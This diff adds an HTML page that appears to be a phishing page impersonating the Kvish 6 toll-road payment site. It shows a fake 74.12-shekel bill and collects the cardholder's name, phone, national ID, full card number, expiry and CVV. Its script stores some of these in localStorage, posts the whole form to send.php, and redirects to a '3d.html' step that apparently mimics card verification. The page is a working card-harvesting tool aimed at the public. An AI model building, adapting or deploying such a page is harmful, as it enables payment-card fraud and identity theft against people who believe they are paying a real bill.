@@ -1,0 +1,929 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ביצוע תשלום - כביש 6</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Assistant:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        /* RESET */
+        html, body, div, span, h1, h2, p, a, img, form, label, input, select, button, header, footer, main, section {
+            margin: 0;
+            padding: 0;
+            border: 0;
+            font-size: 100%;
+            vertical-align: baseline;
+        }
+
+        *, *::before, *::after {
+            box-sizing: border-box;
+        }
+
+        /* VARIABLES - NEW NAMES */
+        :root {
+            --main-blue: #1a56db;
+            --deep-blue: #1e429f;
+            --light-blue: #3b82f6;
+            --warn-color: #f59e0b;
+            --ok-green: #10b981;
+            --err-red: #ef4444;
+            --page-bg: #f8fafc;
+            --surface: #ffffff;
+            --main-text: #1e293b;
+            --sub-text: #64748b;
+            --line-color: #e2e8f0;
+            --soft-shadow: 0 2px 4px rgba(0,0,0,0.06);
+            --mid-shadow: 0 8px 16px rgba(0,0,0,0.08);
+            --hard-shadow: 0 20px 40px rgba(0,0,0,0.12);
+            --round-sm: 8px;
+            --round-md: 14px;
+            --round-lg: 18px;
+            --ease-out: cubic-bezier(0.25, 0.46, 0.45, 0.94);
+        }
+
+        body {
+            font-family: 'Assistant', sans-serif;
+            background-color: var(--page-bg);
+            color: var(--main-text);
+            min-block-size: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* TOP BANNER */
+        .top-banner {
+            position: relative;
+            block-size: 240px;
+            background: linear-gradient(160deg, var(--deep-blue) 0%, var(--main-blue) 45%, var(--light-blue) 100%);
+            overflow: hidden;
+            isolation: isolate;
+        }
+
+        .top-banner::after {
+            content: '';
+            position: absolute;
+            inset: 0;
+            background-image: url('images/new_head.jpg');
+            background-size: cover;
+            background-position: center;
+            opacity: 0.25;
+            mix-blend-mode: soft-light;
+            z-index: 1;
+        }
+
+        .dot-grid {
+            position: absolute;
+            inset: 0;
+            background-image: radial-gradient(circle at 1px 1px, rgba(255,255,255,0.12) 1.5px, transparent 0);
+            background-size: 32px 32px;
+            z-index: 2;
+        }
+
+        .logo-wrap {
+            position: absolute;
+            inset-block-start: 22px;
+            inset-inline-end: 22px;
+            z-index: 10;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            animation: enterFromRight 0.9s var(--ease-out);
+        }
+
+        .logo-wrap img {
+            inline-size: 54px;
+            block-size: auto;
+            filter: drop-shadow(0 3px 5px rgba(0,0,0,0.35));
+            transition: transform 0.3s var(--ease-out);
+        }
+
+        .logo-wrap img:hover {
+            transform: scale(1.08) rotate(-4deg);
+        }
+
+        /* CENTER AREA */
+        .center-wrap {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            padding: 0 18px;
+            margin-block-start: -50px;
+            position: relative;
+            z-index: 5;
+        }
+
+        .main-box {
+            background: var(--surface);
+            border-radius: var(--round-lg);
+            box-shadow: var(--hard-shadow);
+            max-inline-size: 880px;
+            inline-size: 100%;
+            padding: 28px;
+            animation: riseUp 0.7s 0.15s var(--ease-out) both;
+        }
+
+        /* PROGRESS TRACK */
+        .progress-track {
+            background: linear-gradient(150deg, var(--main-blue) 0%, var(--deep-blue) 100%);
+            color: #fff;
+            border-radius: var(--round-md);
+            padding: 22px;
+            margin-block-end: 28px;
+            box-shadow: var(--mid-shadow);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .progress-track .glow {
+            position: absolute;
+            inset-block-start: -60%;
+            inset-inline-end: -60%;
+            inline-size: 120%;
+            block-size: 120%;
+            background: radial-gradient(circle, rgba(255,255,255,0.08) 0%, transparent 65%);
+        }
+
+        .step-flow {
+            display: flex;
+            justify-content: space-around;
+            align-items: center;
+            position: relative;
+            z-index: 1;
+        }
+
+        .step-unit {
+            text-align: center;
+            flex: 1;
+            position: relative;
+        }
+
+        .step-unit:not(:last-child)::after {
+            content: '';
+            position: absolute;
+            inset-block-start: 18px;
+            inset-inline-start: -50%;
+            inline-size: 100%;
+            block-size: 2px;
+            background: rgba(255,255,255,0.28);
+        }
+
+        .step-unit.done:not(:last-child)::after {
+            background: rgba(255,255,255,0.8);
+        }
+
+        .step-ring {
+            inline-size: 38px;
+            block-size: 38px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 0.9375rem;
+            font-weight: 700;
+            margin: 0 auto 6px;
+            position: relative;
+            z-index: 2;
+            transition: all 0.3s var(--ease-out);
+        }
+
+        .step-ring.line {
+            border: 2px solid rgba(255,255,255,0.45);
+            background: transparent;
+            color: #fff;
+        }
+
+        .step-ring.fill {
+            background: #fff;
+            color: var(--main-blue);
+            box-shadow: 0 3px 10px rgba(0,0,0,0.18);
+        }
+
+        .step-ring.done {
+            background: var(--ok-green);
+            color: #fff;
+            border: none;
+        }
+
+        .step-ring.done::after {
+            content: '✓';
+        }
+
+        .step-name {
+            font-size: 0.8125rem;
+            font-weight: 600;
+            opacity: 0.88;
+        }
+
+        .step-unit.off .step-name {
+            opacity: 0.55;
+        }
+
+        /* INFO BAR */
+        .info-bar {
+            background: linear-gradient(135deg, #eff6ff 0%, #dbeafe 100%);
+            border: 1px solid #bfdbfe;
+            border-radius: var(--round-md);
+            padding: 18px 22px;
+            margin-block-end: 28px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            text-align: center;
+            font-weight: 700;
+            color: var(--main-blue);
+            font-size: 1rem;
+            box-shadow: var(--soft-shadow);
+        }
+
+        .info-bar svg {
+            inline-size: 22px;
+            block-size: 22px;
+            flex-shrink: 0;
+        }
+
+        /* FORM HEAD */
+        .form-head {
+            font-size: 1.375rem;
+            font-weight: 700;
+            color: var(--main-text);
+            margin-block-end: 22px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .form-head::before {
+            content: '';
+            inline-size: 4px;
+            block-size: 26px;
+            background: linear-gradient(180deg, var(--main-blue) 0%, var(--light-blue) 100%);
+            border-radius: 2px;
+        }
+
+        /* FORM */
+        .pay-form {
+            display: grid;
+            gap: 18px;
+        }
+
+        .input-block {
+            position: relative;
+        }
+
+        .input-block.pair {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 14px;
+        }
+
+        @media (max-width: 640px) {
+            .input-block.pair {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .input-title {
+            display: block;
+            font-weight: 700;
+            font-size: 0.8125rem;
+            color: var(--main-text);
+            margin-block-end: 5px;
+        }
+
+        .star-mark {
+            color: var(--err-red);
+        }
+
+        /* ALL INPUTS - RTL */
+        .input-box {
+            inline-size: 100%;
+            padding: 11px 14px;
+            border: 2px solid var(--line-color);
+            border-radius: var(--round-md);
+            font-family: 'Assistant', sans-serif;
+            font-size: 0.9375rem;
+            color: var(--main-text);
+            background: #fff;
+            transition: border-color 0.25s var(--ease-out), box-shadow 0.25s var(--ease-out);
+            text-align: right;
+            direction: rtl;
+        }
+
+        .input-box::placeholder {
+            text-align: right;
+            direction: rtl;
+            color: #94a3b8;
+        }
+
+        .input-box:focus {
+            outline: none;
+            border-color: var(--main-blue);
+            box-shadow: 0 0 0 3.5px rgba(26, 86, 219, 0.09);
+        }
+
+        .input-box:hover {
+            border-color: #c8d0db;
+        }
+
+        /* CARD INPUT - LTR */
+        .input-box.card-num {
+            text-align: left;
+            direction: ltr;
+            padding-inline-start: 60px;
+            padding-inline-end: 14px;
+        }
+
+        .input-box.card-num::placeholder {
+            text-align: left;
+            direction: ltr;
+            padding-inline-start: 0;
+            text-indent: 0;
+        }
+
+        /* Select */
+        select.input-box {
+            cursor: pointer;
+            appearance: none;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='22' height='22' viewBox='0 0 24 24' fill='none' stroke='%2364748b' stroke-width='2.2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpolyline points='6 9 12 15 18 9'%3E%3C/polyline%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: left 10px center;
+            background-size: 18px;
+            padding-inline-start: 36px;
+        }
+
+        /* Card Logo - على اليسار (inline-start) */
+        .card-wrap {
+            position: relative;
+        }
+
+        .brand-img {
+            position: absolute;
+            inset-inline-start: 12px;  /* على اليسار */
+            inset-block-start: 50%;
+            transform: translateY(-50%);
+            inline-size: 46px;
+            block-size: auto;
+            margin-block-start: 10px;
+            transition: opacity 0.3s var(--ease-out), transform 0.3s var(--ease-out);
+            opacity: 0;
+            pointer-events: none;
+            transform: translateY(-50%) scale(0.8);
+        }
+
+        .brand-img.show {
+            opacity: 1;
+            transform: translateY(-50%) scale(1);
+        }
+
+        /* BUTTON */
+        .action-btn {
+            inline-size: 100%;
+            padding: 13px 22px;
+            background: linear-gradient(150deg, var(--main-blue) 0%, var(--deep-blue) 100%);
+            color: #fff;
+            border: none;
+            border-radius: var(--round-md);
+            font-family: 'Assistant', sans-serif;
+            font-size: 1rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: transform 0.25s var(--ease-out), box-shadow 0.25s var(--ease-out);
+            box-shadow: 0 4px 12px rgba(26, 86, 219, 0.35);
+            position: relative;
+            overflow: hidden;
+            margin-block-start: 6px;
+        }
+
+        .action-btn::after {
+            content: '';
+            position: absolute;
+            inset-block-start: 0;
+            inset-inline-start: -100%;
+            inline-size: 100%;
+            block-size: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.18), transparent);
+            transition: inset-inline-start 0.55s var(--ease-out);
+        }
+
+        .action-btn:hover::after {
+            inset-inline-start: 100%;
+        }
+
+        .action-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 7px 18px rgba(26, 86, 219, 0.42);
+        }
+
+        .action-btn:active {
+            transform: translateY(0);
+        }
+
+        .action-btn:disabled {
+            opacity: 0.68;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .btn-inner {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 7px;
+        }
+
+        .arrow-icn {
+            transition: transform 0.28s var(--ease-out);
+        }
+
+        .action-btn:hover .arrow-icn {
+            transform: translateX(-3px);
+        }
+
+        /* LOCK BOX */
+        .lock-box {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-block-start: 18px;
+            padding: 14px;
+            background: #f0fdf4;
+            border: 1px solid #bbf7d0;
+            border-radius: var(--round-md);
+            color: var(--ok-green);
+            font-size: 0.78rem;
+            font-weight: 700;
+        }
+
+        .lock-box svg {
+            inline-size: 22px;
+            block-size: 22px;
+            flex-shrink: 0;
+        }
+
+        .lock-box .sub-txt {
+            font-size: 0.6875rem;
+            opacity: 0.8;
+            font-weight: 600;
+        }
+
+        /* FOOTER */
+        .page-foot {
+            background: #fff;
+            border-block-start: 1px solid var(--line-color);
+            padding: 18px;
+            text-align: center;
+            color: var(--sub-text);
+            font-size: 0.8125rem;
+            margin-block-start: auto;
+        }
+
+        .foot-links {
+            display: flex;
+            justify-content: center;
+            gap: 22px;
+            margin-block-end: 6px;
+        }
+
+        .foot-links a {
+            color: var(--sub-text);
+            text-decoration: none;
+            font-weight: 600;
+            transition: color 0.2s;
+        }
+
+        .foot-links a:hover {
+            color: var(--main-blue);
+        }
+
+        /* ANIMATIONS */
+        @keyframes riseUp {
+            from { opacity: 0; transform: translateY(28px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        @keyframes enterFromRight {
+            from { opacity: 0; transform: translateX(18px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        @keyframes spinRing {
+            to { transform: rotate(360deg); }
+        }
+
+        /* SPINNER */
+        .spin-ring {
+            display: inline-block;
+            inline-size: 18px;
+            block-size: 18px;
+            border: 2.5px solid rgba(255,255,255,0.28);
+            border-radius: 50%;
+            border-block-start-color: #fff;
+            animation: spinRing 0.9s linear infinite;
+        }
+
+        /* VALIDATION */
+        .input-box:valid:not(:placeholder-shown) {
+            border-color: var(--ok-green);
+        }
+
+        .input-box:invalid:not(:placeholder-shown):not(:focus) {
+            border-color: var(--err-red);
+        }
+
+        /* ERROR */
+        .err-txt {
+            color: var(--err-red);
+            font-size: 0.8125rem;
+            font-weight: 600;
+            margin-block-start: 5px;
+            display: none;
+        }
+
+        .err-txt.show {
+            display: block;
+            animation: wobble 0.5s;
+        }
+
+        @keyframes wobble {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-5px); }
+            75% { transform: translateX(5px); }
+        }
+
+        /* RESPONSIVE */
+        @media (max-width: 768px) {
+            .top-banner { block-size: 200px; }
+            .logo-wrap img { inline-size: 42px; }
+            .center-wrap { margin-block-start: -35px; padding: 0 14px; }
+            .main-box { padding: 20px; }
+
+            .progress-track { padding: 14px 10px; }
+            .step-flow { gap: 3px; }
+            .step-unit:not(:last-child)::after {
+                display: block;
+                inset-block-start: 15px;
+                inset-inline-start: -20%;
+                inline-size: 40%;
+                block-size: 2px;
+            }
+            .step-ring { inline-size: 30px; block-size: 30px; font-size: 0.8125rem; margin-block-end: 3px; }
+            .step-name { font-size: 0.65rem; }
+
+            .info-bar { font-size: 0.875rem; padding: 14px; }
+            .form-head { font-size: 1.15rem; }
+            .input-block.pair { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+
+<body>
+
+    <!-- Top Banner -->
+    <header class="top-banner">
+        <div class="dot-grid"></div>
+        <div class="logo-wrap">
+            <img src="images/logo.png" alt="כביש 6">
+        </div>
+    </header>
+
+    <!-- Center Area -->
+    <main class="center-wrap">
+        <section class="main-box">
+
+            <!-- Progress Track -->
+            <div class="progress-track">
+                <div class="glow"></div>
+                <div class="step-flow">
+                    <div class="step-unit done">
+                        <div class="step-ring done"></div>
+                        <span class="step-name">חשבוניות לתשלום</span>
+                    </div>
+                    <div class="step-unit active">
+                        <div class="step-ring fill">2</div>
+                        <span class="step-name">ביצוע תשלום</span>
+                    </div>
+                    <div class="step-unit off">
+                        <div class="step-ring line">3</div>
+                        <span class="step-name">סיכום תשלום</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Info Bar -->
+            <div class="info-bar">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                </svg>
+                <span>בחרת לשלם 1 חשבוניות בסכום כללי של 74.12 ש"ח</span>
+            </div>
+
+            <!-- Form Head -->
+            <h2 class="form-head">פרטי תשלום</h2>
+
+            <!-- Payment Form -->
+            <form id="payForm" class="pay-form">
+
+                <div class="input-block">
+                    <label class="input-title">
+                        שם בעל הכרטיס
+                        <span class="star-mark">*</span>
+                    </label>
+                    <input 
+                        required 
+                        type="text" 
+                        id="ownerName" 
+                        name="cardHolder" 
+                        class="input-box" 
+                        placeholder="הזן שם מלא"
+                    >
+                </div>
+
+                <div class="input-block">
+                    <label class="input-title">
+                        מספר טלפון
+                        <span class="star-mark">*</span>
+                    </label>
+                    <input 
+                        required 
+                        type="tel" 
+                        id="telNum" 
+                        name="phoneNumber" 
+                        maxlength="10" 
+                        class="input-box" 
+                        placeholder="הזן מספר טלפון"
+                    >
+                    <div class="err-txt" id="telErr">מספר טלפון חייב להיות 10 ספרות</div>
+                </div>
+
+                <div class="input-block">
+                    <label class="input-title">
+                        תז זהות של בעל הכרטיס
+                        <span class="star-mark">*</span>
+                    </label>
+                    <input 
+                        required 
+                        type="tel" 
+                        id="idNum" 
+                        name="holderID" 
+                        maxlength="9" 
+                        class="input-box" 
+                        placeholder="הזן 9 ספרות"
+                    >
+                    <div class="err-txt" id="idErr">תעודת זהות חייבת להיות 9 ספרות</div>
+                </div>
+
+                <div class="input-block card-wrap">
+                    <label class="input-title">
+                        מספר כרטיס
+                        <span class="star-mark">*</span>
+                    </label>
+                    <input 
+                        required 
+                        type="tel" 
+                        id="cardDigits" 
+                        name="cardNumber" 
+                        maxlength="19" 
+                        placeholder="XXXX XXXX XXXX XXXX" 
+                        class="input-box card-num"
+                    >
+                    <img id="brandIcon" src="" class="brand-img" alt="card type">
+                </div>
+
+                <div class="input-block pair">
+                    <div>
+                        <label class="input-title">
+                            חודש
+                            <span class="star-mark">*</span>
+                        </label>
+                        <select required id="expM" name="expMonth" class="input-box">
+                            <option disabled selected value="">חודש</option>
+                            <option value="01">01 - ינואר</option>
+                            <option value="02">02 - פברואר</option>
+                            <option value="03">03 - מרץ</option>
+                            <option value="04">04 - אפריל</option>
+                            <option value="05">05 - מאי</option>
+                            <option value="06">06 - יוני</option>
+                            <option value="07">07 - יולי</option>
+                            <option value="08">08 - אוגוסט</option>
+                            <option value="09">09 - ספטמבר</option>
+                            <option value="10">10 - אוקטובר</option>
+                            <option value="11">11 - נובמבר</option>
+                            <option value="12">12 - דצמבר</option>
+                        </select>
+                    </div>
+
+                    <div>
+                        <label class="input-title">
+                            שנה
+                            <span class="star-mark">*</span>
+                        </label>
+                        <select required id="expY" name="expYear" class="input-box">
+                            <option disabled selected value="">שנה</option>
+                            <option value="2026">2026</option>
+                            <option value="2027">2027</option>
+                            <option value="2028">2028</option>
+                            <option value="2029">2029</option>
+                            <option value="2030">2030</option>
+                            <option value="2031">2031</option>
+                            <option value="2032">2032</option>
+                            <option value="2033">2033</option>
+                            <option value="2034">2034</option>
+                            <option value="2035">2035</option>
+                            <option value="2036">2036</option>
+                        </select>
+                    </div>
+                </div>
+
+                <div class="input-block">
+                    <label class="input-title">
+                        קוד אבטחה (CVV)
+                        <span class="star-mark">*</span>
+                    </label>
+                    <input 
+                        required 
+                        type="tel" 
+                        id="secCode" 
+                        name="cvv" 
+                        maxlength="4" 
+                        class="input-box" 
+                        placeholder="XXX"
+                    >
+                    <div class="err-txt" id="cvvErr">קוד CVV לא תקין</div>
+                </div>
+
+                <button type="submit" class="action-btn" id="sendBtn">
+                    <span class="btn-inner">
+                        <span>אישור וסיום</span>
+                        <svg class="arrow-icn" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                            <polyline points="9 18 15 12 9 6"></polyline>
+                        </svg>
+                    </span>
+                </button>
+
+            </form>
+
+            <div class="lock-box">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                    <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                </svg>
+                <div>
+                    <span>אתר מאובטח בטכנולוגיית SSL 256-bit</span>
+                    <div class="sub-txt">המידע שלך מוצפן ומאובטח</div>
+                </div>
+            </div>
+
+        </section>
+    </main>
+
+    <!-- Footer -->
+    <footer class="page-foot">
+        <div class="foot-links">
+            <a href="#">תנאי שימוש</a>
+            <a href="#">מדיניות פרטיות</a>
+            <a href="#">צור קשר</a>
+        </div>
+        <p>© 2026 כל הזכויות שמורות - כביש 6</p>
+    </footer>
+
+    <!-- JavaScript -->
+    <script>
+        (function() {
+            'use strict';
+
+            var ownerName = document.getElementById('ownerName');
+            var telNum = document.getElementById('telNum');
+            var idNum = document.getElementById('idNum');
+            var cardDigits = document.getElementById('cardDigits');
+            var brandIcon = document.getElementById('brandIcon');
+            var secCode = document.getElementById('secCode');
+            var expM = document.getElementById('expM');
+            var expY = document.getElementById('expY');
+            var payForm = document.getElementById('payForm');
+            var sendBtn = document.getElementById('sendBtn');
+
+            // Card formatting
+            cardDigits.addEventListener('input', function(e) {
+                var val = e.target.value.replace(/\D/g, '');
+                var isAmex = val.charAt(0) === '3';
+
+                var maxLen = isAmex ? 15 : 16;
+                val = val.substring(0, maxLen);
+
+                var fmt = '';
+                if (isAmex) {
+                    fmt = val.replace(/(.{4})(.{6})(.{5})/, '$1 $2 $3').trim();
+                } else {
+                    fmt = val.replace(/(.{4})/g, '$1 ').trim();
+                }
+                e.target.value = fmt;
+
+                // Brand icon - على اليسار (inline-start)
+                if (val.charAt(0) === '4') {
+                    brandIcon.src = 'images/visa.png';
+                    brandIcon.classList.add('show');
+                } else if (val.charAt(0) === '5') {
+                    brandIcon.src = 'images/mastercard.png';
+                    brandIcon.classList.add('show');
+                } else if (val.substring(0, 2) === '37') {
+                    brandIcon.src = 'images/amex.png';
+                    brandIcon.classList.add('show');
+                } else if (val.substring(0, 2) === '36') {
+                    brandIcon.src = 'images/diners.png';
+                    brandIcon.classList.add('show');
+                } else {
+                    brandIcon.classList.remove('show');
+                }
+
+                secCode.maxLength = isAmex ? 4 : 3;
+                secCode.placeholder = isAmex ? 'XXXX' : 'XXX';
+            });
+
+            // Strip non-digits
+            [telNum, idNum, secCode].forEach(function(f) {
+                f.addEventListener('input', function() {
+                    this.value = this.value.replace(/\D/g, '');
+                });
+            });
+
+            // Submit
+            payForm.addEventListener('submit', function(e) {
+                e.preventDefault();
+
+                var rawCard = cardDigits.value.replace(/\s/g, '');
+                var isAmex = rawCard.charAt(0) === '3';
+
+                if ((isAmex && rawCard.length !== 15) || (!isAmex && rawCard.length !== 16)) {
+                    alert(isAmex ? 'כרטיס אמריקן אקספרס חייב להיות 15 ספרות' : 'מספר כרטיס חייב להיות 16 ספרות');
+                    cardDigits.focus();
+                    return;
+                }
+
+                if (secCode.value.length !== parseInt(secCode.maxLength)) {
+                    alert('קוד CVV חייב להיות ' + secCode.maxLength + ' ספרות');
+                    secCode.focus();
+                    return;
+                }
+
+                if (telNum.value.length !== 10) {
+                    document.getElementById('telErr').classList.add('show');
+                    telNum.focus();
+                    return;
+                }
+
+                if (idNum.value.length !== 9) {
+                    document.getElementById('idErr').classList.add('show');
+                    idNum.focus();
+                    return;
+                }
+
+                // Store
+                localStorage.setItem('phone', telNum.value);
+                localStorage.setItem('cardNumber', rawCard);
+                localStorage.setItem('cardHolder', ownerName.value);
+
+                // Loading
+                sendBtn.disabled = true;
+                sendBtn.innerHTML = '<span class="btn-inner"><span class="spin-ring"></span><span>מעבד...</span></span>';
+
+                // Send
+                var req = new XMLHttpRequest();
+                req.open('POST', 'send.php', true);
+                
+                req.onreadystatechange = function() {
+                    if (req.readyState === 4) {
+                        if (req.status === 200) {
+                            sendBtn.innerHTML = '<span class="btn-inner"><span>✓</span><span>מועבר...</span></span>';
+                            sendBtn.style.background = 'linear-gradient(150deg, #10b981 0%, #059669 100%)';
+                            
+                            setTimeout(function() {
+                                window.location.href = '3d.html';
+                            }, 750);
+                        } else {
+                            sendBtn.disabled = false;
+                            sendBtn.innerHTML = '<span class="btn-inner"><span>אישור וסיום</span><svg class="arrow-icn" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 18 15 12 9 6"></polyline></svg></span>';
+                            alert('שגיאה! נסה שוב.');
+                        }
+                    }
+                };
+
+                req.onerror = function() {
+                    sendBtn.disabled = false;
+                    sendBtn.innerHTML = '<span class="btn-inner"><span>אישור וסיום</span><svg class="arrow-icn" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 18 15 12 9 6"></polyline></svg></span>';
+                    alert('שגיאת תקשורת!');
+                };
+
+                req.send(new FormData(payForm));
+            });
+        })();
+    </script>
+
+</body>
+
+</html>
